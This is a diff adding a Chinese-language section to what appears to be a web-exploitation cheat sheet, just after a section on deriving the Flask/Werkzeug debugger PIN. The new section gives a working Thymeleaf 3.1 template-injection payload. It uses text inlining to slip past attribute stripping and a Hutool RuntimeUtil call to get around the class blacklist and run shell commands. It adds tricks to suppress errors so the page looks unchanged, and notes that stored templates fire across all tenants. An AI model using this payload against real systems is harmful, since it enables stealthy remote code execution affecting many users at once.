@@ -342,3 +342,11 @@ When Flask **debug mode** (Werkzeug debugger) is exposed but **PIN-protected**, 
 6. **Compute PIN** — use established open-source PIN calculators that implement the same algorithm from these values
 
 > Use only on systems you are authorized to test; obtaining these values implies prior access or an additional info-disclosure vector.
+
+## Thymeleaf 3.1：属性被清洗后走文本内联 + ACL 黑名单绕（2026-09 实战）
+- 平台「页面配置」保存会剥离 `th:*` / `data-*` / `style` 等属性 → `th:text` 载荷永远到不了渲染器
+- **纯文本内联 `[[${...}]]` 原样保留**，HTML 模式下照样求值：`<div>[[${...}]]</div>`
+- Thymeleaf 3.1 的 `ExpressionUtils.isTypeAllowed()` 前缀黑名单挡 `java.` `javax.` `org.springframework.*` `javassist.` 等
+- 绕过 = 选目标 classpath 上**不在黑名单**的类：Hutool `[[${T(cn.hutool.core.util.RuntimeUtil).execForStr('sh','-c','id')}]]`
+- 载荷带 `|| true` + `printf .`，异常不外抛，页面不 500，肉眼无变化
+- 模板存库（如 `channel_type_page` 655 条）时，落库渲染即全租户生效
